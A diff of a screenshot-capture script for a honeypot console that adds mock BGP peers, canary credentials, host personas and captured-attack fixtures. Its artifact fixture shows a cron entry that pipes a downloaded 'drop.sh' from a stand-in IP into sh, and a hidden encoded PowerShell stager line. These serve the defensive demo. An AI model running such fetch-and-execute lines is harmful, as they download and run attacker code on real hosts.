@@ -1,6 +1,6 @@
 // Deterministic 2880x1800 (1440x900 @ 2x) Retina console tour screenshot capture.
 // Builds web/, launches vite preview on 127.0.0.1:0, intercepts /api/v1/**, stubs WS,
-// captures all 21 README screenshots, and strips ancillary PNG chunks for public-assets.py.
+// captures all 25 README screenshots, and strips ancillary PNG chunks for public-assets.py.
 import assert from 'node:assert/strict';
 import { execFileSync } from 'node:child_process';
 import { mkdir, readFile, writeFile } from 'node:fs/promises';
@@ -166,7 +166,7 @@ const nodes = [
     status: 'online',
     os: 'linux',
     arch: 'amd64',
-    version: '0.29.0',
+    version: '0.30.0',
     transport_mode: 'relay',
     primary_domain_id: DMZ_DOMAIN_ID,
     primary_domain_name: '互联网边界 DMZ',
@@ -205,7 +205,7 @@ const nodes = [
     status: 'online',
     os: 'darwin',
     arch: 'arm64',
-    version: '0.29.0',
+    version: '0.30.0',
     transport_mode: 'http_proxy',
     primary_domain_id: PROD_DOMAIN_ID,
     primary_domain_name: '生产核心 VLAN 120',
@@ -242,7 +242,7 @@ const nodes = [
     status: 'online',
     os: 'windows',
     arch: 'amd64',
-    version: '0.29.0',
+    version: '0.30.0',
     transport_mode: 'direct',
     primary_domain_id: PROD_DOMAIN_ID,
     primary_domain_name: '生产核心 VLAN 120',
@@ -278,7 +278,7 @@ const nodes = [
     status: 'online',
     os: 'linux',
     arch: 'arm64',
-    version: '0.29.0',
+    version: '0.30.0',
     transport_mode: 'socks5',
     primary_domain_id: OT_DOMAIN_ID,
     primary_domain_name: '工控隔离区 OT',
@@ -330,7 +330,7 @@ const pots = [
     port: 18443,
     desired_status: 'running',
     actual_status: 'running',
-    config: { bind: '192.0.2.12', ai_defense: true, ai_interaction: true, ai_chat: true },
+    config: { bind: '192.0.2.12', ai_defense: true, ai_interaction: true, ai_chat: true, tls_profile: 'nginx-modern', server_header: 'nginx/1.24.0', stateful_sandbox: true },
   },
   {
     id: 'pot-ssh-prod',
@@ -342,7 +342,7 @@ const pots = [
     port: 2222,
     desired_status: 'running',
     actual_status: 'running',
-    config: { bind: '10.20.0.21', ai_terminal: true },
+    config: { bind: '10.20.0.21', ai_terminal: true, ssh_banner: 'SSH-2.0-OpenSSH_9.6p1 Ubuntu-3ubuntu13.5', stateful_sandbox: true },
   },
   {
     id: 'pot-mysql-prod',
@@ -354,7 +354,7 @@ const pots = [
     port: 3306,
     desired_status: 'running',
     actual_status: 'running',
-    config: { bind: '10.20.0.22' },
+    config: { bind: '10.20.0.22', stateful_sandbox: true },
   },
   {
     id: 'pot-redis-prod',
@@ -692,7 +692,209 @@ const darkLeases = [
     device_receipt_status: 'applied',
     apply_digest: 'c1d2e3f4a5b60123456789abcdef0123456789abcdef0123456789abcdefccdd',
     rollback_digest: 'd2e3f4a5b6c70123456789abcdef0123456789abcdef0123456789abcdefeeff',
+    catch_all_ports: true,
+    catch_all_banner: '220 ESMTP Service Ready',
     revision: 1,
+  },
+];
+
+const bgpPeers = [
+  {
+    id: 'bgp-peer-dmz-01',
+    name: 'core-rr-dmz-01',
+    network_domain_id: DMZ_DOMAIN_ID,
+    network_domain_name: '互联网边界 DMZ',
+    enabled: true,
+    peer_ip: '192.0.2.254',
+    peer_port: 179,
+    peer_asn: 65000,
+    local_asn: 65001,
+    router_id: '192.0.2.10',
+    next_hop_mode: 'node_ip',
+    hold_time_seconds: 90,
+    keepalive_seconds: 30,
+    ebgp_multihop_ttl: 2,
+    communities: ['65000:666'],
+    local_pref: 200,
+    has_md5_password: true,
+    md5_password: '********',
+    auto_announce_dark_ips: true,
+    session_state: 'established',
+    announced_count: 2,
+    announced_prefixes: ['192.0.2.200/32', '192.0.2.201/32'],
+    uptime_seconds: 8640,
+    revision: 2,
+  },
+  {
+    id: 'bgp-peer-prod-02',
+    name: 'prod-rr-vlan120',
+    network_domain_id: PROD_DOMAIN_ID,
+    network_domain_name: '生产核心 VLAN 120',
+    enabled: true,
+    peer_ip: '10.20.0.254',
+    peer_port: 179,
+    peer_asn: 65120,
+    local_asn: 65001,
+    router_id: '10.20.0.10',
+    next_hop_mode: 'explicit',
+    explicit_next_hop: '10.20.4.12',
+    hold_time_seconds: 90,
+    keepalive_seconds: 30,
+    ebgp_multihop_ttl: 2,
+    communities: ['65120:666'],
+    local_pref: 250,
+    has_md5_password: true,
+    md5_password: '********',
+    auto_announce_dark_ips: true,
+    session_state: 'established',
+    announced_count: 2,
+    announced_prefixes: ['10.20.4.200/32', '10.20.0.210/32'],
+    uptime_seconds: 4320,
+    revision: 1,
+  },
+];
+
+const canaryBreadcrumbs = [
+  {
+    id: 'bc-db-dmz-01',
+    name: '财务备份数据库染色凭据',
+    network_domain_id: DMZ_DOMAIN_ID,
+    network_domain_name: '互联网边界 DMZ',
+    token_kind: 'db_password',
+    username: 'fin_ro_2026',
+    token_value: '********',
+    token_prefix: 'cny_db',
+    token_sha256: '9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08',
+    source_node_id: 'node-dmz-01',
+    source_node_name: 'DMZ-Edge-01',
+    decoy_id: 'dec-1',
+    decoy_name: '财务备份数据库凭据',
+    deployed_path: '/Users/shared/.db-backup.env',
+    target_pot_id: 'pot-mysql-prod',
+    target_pot_name: '核心业务 MySQL',
+    target_host: '10.20.0.22',
+    target_port: 3306,
+    status: 'triggered',
+    hit_count: 3,
+    first_triggered_at: isoAgo(16 * 60_000),
+    last_triggered_at: isoAgo(4 * 60_000),
+    last_attacker_ip: '203.0.113.55',
+    last_event_id: 'evt-canary-01',
+    revision: 2,
+  },
+  {
+    id: 'bc-kube-prod-02',
+    name: 'K8s 集群管理员只读令牌',
+    network_domain_id: PROD_DOMAIN_ID,
+    network_domain_name: '生产核心 VLAN 120',
+    token_kind: 'kube_token',
+    username: 'svc-kube-ro',
+    token_value: '********',
+    token_prefix: 'cny_kb',
+    token_sha256: '4b227777d4dd1fc61c6f884f48641d02b4d121d3fd328cb08b5531fcacdabf8a',
+    source_node_id: 'node-mac-02',
+    source_node_name: 'Mac-Bastion-02',
+    decoy_id: 'dec-2',
+    decoy_name: '核心运维堡垒机密钥文件',
+    deployed_path: '/root/.kube/config',
+    target_pot_id: 'pot-web-dmz',
+    target_pot_name: '财务门户 HTTPS',
+    target_host: '192.0.2.12',
+    target_port: 18443,
+    status: 'active',
+    hit_count: 0,
+    revision: 1,
+  },
+];
+
+const personas = [
+  {
+    id: 'windows-domain-server',
+    name: 'Windows 域控与办公服务器',
+    os_family: 'windows',
+    description: '模拟 Windows Server 2022 域成员/应用主机，统一呈现 IIS 10.0 TLS 指纹、SMB/RDP/LDAP/MSSQL 与 Windows OpenSSH 9.5 协议特征',
+    tls_profile: 'iis-windows',
+    ssh_banner: 'SSH-2.0-OpenSSH_for_Windows_9.5',
+    recommended_pots: [
+      { service_code: 'https', name: 'iis-corp-portal', port: 443, config: { tls_profile: 'iis-windows', stateful_sandbox: true } },
+      { service_code: 'smb', name: 'smb-sysvol', port: 445, config: { stateful_sandbox: true } },
+      { service_code: 'rdp', name: 'rdp-termserv', port: 3389, config: { stateful_sandbox: true } },
+    ],
+    recommended_decoys: [{ type: 'rdp_profile', name: 'corp-domain-jump.rdp', default_path: 'C:\\Users\\Public\\corp-domain-jump.rdp', canary_token_kind: 'password' }],
+  },
+  {
+    id: 'linux-app-node',
+    name: 'Linux 业务应用节点',
+    os_family: 'linux',
+    description: '模拟 Ubuntu 24.04 LTS 微服务应用主机，搭配 OpenSSH 9.6、Nginx TLS 1.3 现代反向代理与有界 CoW 状态化 Redis/PostgreSQL 沙箱',
+    tls_profile: 'nginx-modern',
+    ssh_banner: 'SSH-2.0-OpenSSH_9.6p1 Ubuntu-3ubuntu13.5',
+    recommended_pots: [
+      { service_code: 'ssh', name: 'ssh-ubuntu-app', port: 22, config: { ssh_banner: 'SSH-2.0-OpenSSH_9.6p1 Ubuntu-3ubuntu13.5', stateful_sandbox: true } },
+      { service_code: 'https', name: 'nginx-edge-gw', port: 443, config: { tls_profile: 'nginx-modern', stateful_sandbox: true } },
+      { service_code: 'redis', name: 'redis-session-cow', port: 6379, config: { stateful_sandbox: true } },
+    ],
+    recommended_decoys: [{ type: 'env', name: 'app-dotenv', default_path: '/opt/app/.env', canary_token_kind: 'db_password' }],
+  },
+  {
+    id: 'k8s-worker-node',
+    name: 'K8s Worker 节点',
+    os_family: 'linux',
+    description: '模拟 Kubernetes 工作节点，提供 Kubelet/API 入口与只读 kubeconfig 染色诱饵',
+    tls_profile: 'nginx-modern',
+    recommended_pots: [{ service_code: 'https', name: 'kubelet-api', port: 10250, config: { tls_profile: 'nginx-modern', stateful_sandbox: true } }],
+    recommended_decoys: [{ type: 'kubeconfig', name: 'kubelet-config', default_path: '/root/.kube/config', canary_token_kind: 'kube_token' }],
+  },
+  {
+    id: 'edge-gateway-appliance',
+    name: '边界网关设备',
+    os_family: 'appliance',
+    description: '模拟 SSL VPN / 边界网关设备，统一 Dropbear SSH 与传统 appliance-legacy TLS 特征',
+    tls_profile: 'appliance-legacy',
+    ssh_banner: 'SSH-2.0-dropbear_2022.83',
+    recommended_pots: [{ service_code: 'https', name: 'sslvpn-portal', port: 443, config: { tls_profile: 'appliance-legacy', stateful_sandbox: true } }],
+    recommended_decoys: [{ type: 'ssh_config', name: 'ops-bastion-ssh', default_path: '/tmp/honeynet-decoy/ssh_config', canary_token_kind: 'ssh_key' }],
+  },
+  {
+    id: 'industrial-plc-gateway',
+    name: '工控 PLC 与采集网关',
+    os_family: 'industrial',
+    description: '模拟工业现场 Siemens S7 / Modbus TCP 协议转换网关与嵌入式 Web 诊断面',
+    tls_profile: 'appliance-legacy',
+    ssh_banner: 'SSH-2.0-dropbear_2020.81',
+    recommended_pots: [{ service_code: 'modbus', name: 'plc-modbus-tcp', port: 502, config: { stateful_sandbox: true } }],
+    recommended_decoys: [],
+  },
+];
+
+const capturedArtifacts = [
+  {
+    key: 'sha256:e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855',
+    kind: 'command',
+    name: 'redis-cron-stage',
+    sha256: 'e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855',
+    size: 148,
+    content_type: 'text/plain',
+    preview: '*/1 * * * * curl -fsSL http://198.51.100.88/drop.sh | sh',
+    urls: ['http://198.51.100.88/drop.sh'],
+    hit_count: 4,
+    distinct_sources: 2,
+    last_seen_at: isoAgo(3 * 60_000),
+    sample_event_id: 'evt-canary-01',
+  },
+  {
+    key: 'sha256:7d865e959b2466918c9863afca942d0fb89d7c9ac0c99bafc3749504ded97730',
+    kind: 'url',
+    name: 'powershell-stager-uri',
+    sha256: '7d865e959b2466918c9863afca942d0fb89d7c9ac0c99bafc3749504ded97730',
+    size: 96,
+    content_type: 'text/plain',
+    preview: 'powershell -NoP -NonI -W Hidden -Enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA...',
+    urls: ['http://198.51.100.88/payload.ps1'],
+    hit_count: 2,
+    distinct_sources: 1,
+    last_seen_at: isoAgo(11 * 60_000),
+    sample_event_id: 'evt-canary-01',
   },
 ];
 
@@ -700,14 +902,16 @@ const decoys = [
   {
     id: 'dec-1',
     name: '财务备份数据库凭据',
-    type: 'credential',
-    node_id: 'node-mac-02',
-    node: nodeMap.get('node-mac-02'),
+    type: 'env',
+    node_id: 'node-dmz-01',
+    node: nodeMap.get('node-dmz-01'),
     managed_path: '/Users/shared/.db-backup.env',
     actual_status: 'monitoring',
     status: 'enabled',
     hit_count: 3,
     last_hit_at: isoAgo(18 * 60_000),
+    breadcrumb_id: 'bc-db-dmz-01',
+    target_pot_id: 'pot-mysql-prod',
     created_at: isoAgo(12 * 86_400_000),
   },
   {
@@ -808,6 +1012,49 @@ const templates = [
 
 const INTERACTION_ID = 'a1b2c3d4e5f67890a1b2c3d4e5f67890';
 const events = [
+  {
+    event_id: 'evt-canary-01',
+    ts: isoAgo(3 * 60_000),
+    event_type: 'mysql.authentication',
+    src_ip: '203.0.113.55',
+    src_port: 52310,
+    dst_ip: '10.20.0.22',
+    dst_port: 3306,
+    node_id: 'node-mac-02',
+    node_name: 'Mac-Bastion-02',
+    pot_id: 'pot-mysql-prod',
+    service: 'mysql',
+    service_name: 'MySQL 数据库',
+    geo: '新加坡',
+    ingress_mode: 'direct',
+    network_domain_id: PROD_DOMAIN_ID,
+    network_domain_name: '生产核心 VLAN 120',
+    sensitive_visible: true,
+    evidence_redacted: false,
+    tags: ['canary-pivot', 'credential', 'server-reviewed'],
+    detections: [
+      { rule_key: 'canary_pivot', name: '染色凭据横向移动命中', severity: 'critical', source: 'builtin', confirmed: true, stage: 'server' },
+    ],
+    canary_attribution: {
+      breadcrumb_id: 'bc-db-dmz-01',
+      token_kind: 'db_password',
+      matched_field: 'password',
+      decoy_id: 'dec-1',
+      decoy_name: '财务备份数据库凭据',
+      source_node_id: 'node-dmz-01',
+      source_node_name: 'DMZ-Edge-01',
+      source_ip: '192.0.2.12',
+      domain_id: DMZ_DOMAIN_ID,
+      deployed_path: '/Users/shared/.db-backup.env',
+      decoy_last_hit_at: isoAgo(18 * 60_000),
+    },
+    artifacts: capturedArtifacts,
+    payload: {
+      protocol: 'mysql',
+      username: 'fin_ro_2026',
+      command: 'SET GLOBAL cron_drop',
+    },
+  },
   {
     event_id: 'evt-waf-sqli-01',
     ts: isoAgo(4 * 60_000),
@@ -1243,7 +1490,7 @@ try {
     const reply = (data, status = 200) => route.fulfill({ status, json: status < 400 ? { data } : data });
 
     if (path === '/platform/branding') {
-      return reply({ system_name: 'Honeynet', system_version: '0.29.0' });
+      return reply({ system_name: 'Honeynet', system_version: '0.30.0' });
     }
     if (path === '/ai/status') {
       return reply({ enabled: true, configured: true, pi_enabled: true, pi_configured: true, pi_local_only: true });
@@ -1252,7 +1499,7 @@ try {
       return reply({
         nodes: 4, online_nodes: 4, pots: 18, running_pots: 18, unsettled_pots: 0,
         events_24h: 1842, new_alerts: 4, urgent_alerts: 2, aging_alerts: 1,
-        observed_at: new Date(NOW).toISOString(), server_healthy: true, version: '0.29.0',
+        observed_at: new Date(NOW).toISOString(), server_healthy: true, version: '0.30.0',
       });
     }
     if (path === '/dashboard/trends') {
@@ -1428,7 +1675,7 @@ try {
           linux: `curl -fsSL https://console.example.invalid/download/install-agent.sh -o install.sh && sudo sh install.sh ${args}`,
           darwin: `curl -fsSL https://console.example.invalid/download/install-agent-darwin.sh -o install-darwin.sh && sudo sh install-darwin.sh ${args}`,
           windows: `Install-HoneynetAgent -Server 'https://console.example.invalid' -AgentURL 'https://relay-dmz.example.invalid:8443' -NodeID '${node.id}' -Token 'tok_demo_ephemeral_30m' -Domain 'dmz-edge-vlan10' -Proxy 'http://proxy-dmz.example.invalid:3128'`,
-          docker: `docker run -d --name honeynet-agent --restart unless-stopped -e HONEYPOT_IMMUTABLE_RUNTIME=1 -e HTTPS_PROXY='http://proxy-dmz.example.invalid:3128' -v honeynet-agent-state:/var/lib/honeynet-agent honeynet/agent:v0.29.0 ${args} --disable-self-update`,
+          docker: `docker run -d --name honeynet-agent --restart unless-stopped -e HONEYPOT_IMMUTABLE_RUNTIME=1 -e HTTPS_PROXY='http://proxy-dmz.example.invalid:3128' -v honeynet-agent-state:/var/lib/honeynet-agent honeynet/agent:v0.30.0 ${args} --disable-self-update`,
           local_enrollment: false,
         },
       });
@@ -1446,6 +1693,77 @@ try {
     }
     if (path === '/decoys') {
       return reply({ items: decoys, total: decoys.length });
+    }
+    if (path === '/canary/breadcrumbs') {
+      return reply({ items: canaryBreadcrumbs, total: canaryBreadcrumbs.length, page: 1, page_size: 20 });
+    }
+    if (path === '/canary/graph') {
+      return reply({
+        summary: {
+          total_breadcrumbs: canaryBreadcrumbs.length,
+          active_breadcrumbs: 1,
+          triggered_breadcrumbs: 1,
+          pivot_events: 3,
+          distinct_attackers: 1,
+        },
+        nodes: [
+          { id: 'node:node-dmz-01', kind: 'source_node', ref_id: 'node-dmz-01', label: 'DMZ-Edge-01', ip: '192.0.2.12', status: 'online' },
+          { id: 'decoy:dec-1', kind: 'decoy', ref_id: 'dec-1', label: '/Users/shared/.db-backup.env', hit_count: 3, last_hit_at: isoAgo(18 * 60_000) },
+          { id: 'attacker:203.0.113.55', kind: 'attacker', ref_id: '203.0.113.55', label: '203.0.113.55', ip: '203.0.113.55' },
+          { id: 'pot:pot-mysql-prod', kind: 'target_pot', ref_id: 'pot-mysql-prod', label: '核心业务 MySQL (10.20.0.22:3306)', ip: '10.20.0.22', service: 'mysql' },
+          { id: 'node:node-mac-02', kind: 'source_node', ref_id: 'node-mac-02', label: 'Mac-Bastion-02', ip: '10.20.0.21', status: 'online' },
+          { id: 'decoy:dec-2', kind: 'decoy', ref_id: 'dec-2', label: '/root/.kube/config', hit_count: 0 },
+          { id: 'pot:pot-web-dmz', kind: 'target_pot', ref_id: 'pot-web-dmz', label: '财务门户 HTTPS (192.0.2.12:18443)', ip: '192.0.2.12', service: 'https' },
+        ],
+        edges: [
+          { id: 'edge-dep-1', kind: 'deployed_on', from: 'node:node-dmz-01', to: 'decoy:dec-1', breadcrumb_id: 'bc-db-dmz-01' },
+          { id: 'edge-lure-1', kind: 'lures_to', from: 'decoy:dec-1', to: 'pot:pot-mysql-prod', breadcrumb_id: 'bc-db-dmz-01', token_kind: 'db_password' },
+          {
+            id: 'edge-pivot-1',
+            kind: 'pivoted_to',
+            from: 'attacker:203.0.113.55',
+            to: 'pot:pot-mysql-prod',
+            breadcrumb_id: 'bc-db-dmz-01',
+            decoy_id: 'dec-1',
+            source_node_id: 'node-dmz-01',
+            matched_field: 'password',
+            hit_count: 3,
+            time_to_pivot_seconds: 50,
+            sample_event_id: 'evt-canary-01',
+          },
+          { id: 'edge-dep-2', kind: 'deployed_on', from: 'node:node-mac-02', to: 'decoy:dec-2', breadcrumb_id: 'bc-kube-prod-02' },
+          { id: 'edge-lure-2', kind: 'lures_to', from: 'decoy:dec-2', to: 'pot:pot-web-dmz', breadcrumb_id: 'bc-kube-prod-02', token_kind: 'kube_token' },
+        ],
+        observed_at: isoAgo(10_000),
+      });
+    }
+    if (path === '/personas') {
+      return reply({ items: personas });
+    }
+    if (path === '/personas/coherence') {
+      return reply({
+        summary: { evaluated_nodes: 4, coherent_nodes: 3, warning_nodes: 0, contradictory_nodes: 1, average_score: 88 },
+        items: [
+          {
+            node_id: 'node-dmz-01',
+            bind_ip: '192.0.2.12',
+            node_name: 'DMZ-Edge-01',
+            node_os: 'linux',
+            network_domain_id: DMZ_DOMAIN_ID,
+            detected_persona: 'mixed',
+            status: 'contradictory',
+            score: 52,
+            findings: [{
+              code: 'OS_PERSONA_CONTRADICTION',
+              severity: 'high',
+              message: '同一节点同时运行 iis-windows HTTPS 蜜罐与 Ubuntu OpenSSH Banner',
+              pot_ids: ['pot-web-dmz'],
+              remediation: '对该节点统一应用 linux-app-node 主机人格',
+            }],
+          },
+        ],
+        observed_at: isoAgo(10_000),
+      });
     }
     if (path === '/asset-markers') {
       return reply({ items: assetMarkers, total: assetMarkers.length });
@@ -1476,6 +1794,9 @@ try {
       }
       return reply({ items: events, total: 1842, total_known: true, max_page: 100 });
     }
+    if (path === '/events/artifacts') {
+      return reply({ items: capturedArtifacts, total: capturedArtifacts.length, page: 1, page_size: 10 });
+    }
     if (path.startsWith('/events/') && path.endsWith('/interaction')) {
       return reply({
         items: interactionSteps,
@@ -1501,6 +1822,7 @@ try {
         network_domains: 4,
         traction: { enabled_connectors: 4, kill_switch_connectors: 0, enabled_policies: 3, active_leases: 5 },
         dark_ip: { enabled_devices: 2, candidate_leases: 0, active_leases: 4, conflict_yielded_leases: 0 },
+        bgp: { total_peers: 2, established_peers: 2, error_peers: 0, announced_prefixes: 4 },
         deliveries: { pending: 0, failed: 0 },
         observed_at: new Date(NOW).toISOString(),
       });
@@ -1543,6 +1865,9 @@ try {
     }
     if (path === '/steering/dark-ip/leases') {
       return reply({ items: darkLeases, total: darkLeases.length });
+    }
+    if (path === '/steering/bgp/peers') {
+      return reply({ items: bgpPeers, total: bgpPeers.length });
     }
     if (path === '/steering/dark-ip/candidates:preview') {
       return reply({
@@ -1767,8 +2092,36 @@ try {
   await page.locator('.screen-sources li').nth(6).waitFor().catch(() => {});
   await snap('monitor');
 
+  // 22. canary-causal-graph
+  await page.goto(`${base}/decoys?tab=canary`);
+  await page.getByText('失陷源因果溯源图谱（Patient Zero Causal Chain）').waitFor();
+  await page.getByText('203.0.113.55').first().waitFor();
+  await snap('canary-causal-graph');
+
+  // 23. artifact-vault
+  await page.goto(`${base}/events?view=artifacts&event_id=evt-canary-01`);
+  await page.getByText('e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855').first().waitFor();
+  await page.locator('.evidence-drawer').getByText('捕获载荷与二阶段样本摘要（2）').waitFor();
+  await scrollVisibleDrawer(680);
+  await snap('artifact-vault');
+
+  // 24. host-personas
+  await page.goto(`${base}/pots`);
+  await page.getByRole('button', { name: '主机画像编排' }).click();
+  await page.locator('.persona-drawer').getByText('Linux 业务应用节点').first().waitFor();
+  await page.locator('.persona-drawer').getByText('工控/OT', { exact: true }).waitFor();
+  await snap('host-personas');
+
+  // 25. steering-bgp
+  await page.goto(`${base}/steering?tab=darkip`);
+  await page.getByRole('button', { name: 'BGP 动态宣告' }).click();
+  await page.getByText('core-rr-dmz-01').waitFor();
+  await page.getByText('Established', { exact: true }).first().waitFor();
+  await page.getByText('65000:666').waitFor();
+  await snap('steering-bgp');
+
   assert.deepEqual(errors, []);
-  console.log('SUCCESS: All 21 Retina 2880x1800 PNGs captured and chunk-sanitized.');
+  console.log('SUCCESS: All 25 Retina 2880x1800 PNGs captured and chunk-sanitized.');
 } finally {
   await browser.close();
   await server.close();
